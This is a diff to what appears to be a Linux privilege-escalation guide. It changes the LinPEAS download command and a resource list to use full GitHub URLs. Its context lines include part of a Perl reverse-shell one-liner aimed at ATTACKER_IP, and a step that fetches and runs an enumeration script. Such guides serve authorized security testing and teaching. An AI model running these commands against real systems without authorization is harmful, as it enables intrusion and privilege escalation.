@@ -138,7 +138,7 @@ Deploy automated scripts for comprehensive enumeration:
 
 ```bash
 # LinPEAS: download first, inspect the script, then execute only in an authorized lab
-curl -L -o linpeas.sh carlospolop/PEASS-ng/releases/latest/download/linpeas.sh
+curl -L -o linpeas.sh https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh
 less linpeas.sh
 chmod +x linpeas.sh
 ./linpeas.sh
@@ -421,8 +421,8 @@ perl -e 'use Socket;$i="ATTACKER_IP";$p=4444;socket(S,PF_INET,SOCK_STREAM,getpro
 
 ### Key Resources
 - GTFOBins: https://gtfobins.github.io
-- LinPEAS: carlospolop/PEASS-ng
-- Linux Exploit Suggester: mzet-/linux-exploit-suggester
+- LinPEAS: https://github.com/carlospolop/PEASS-ng
+- Linux Exploit Suggester: https://github.com/mzet-/linux-exploit-suggester
 
 
 ## Troubleshooting
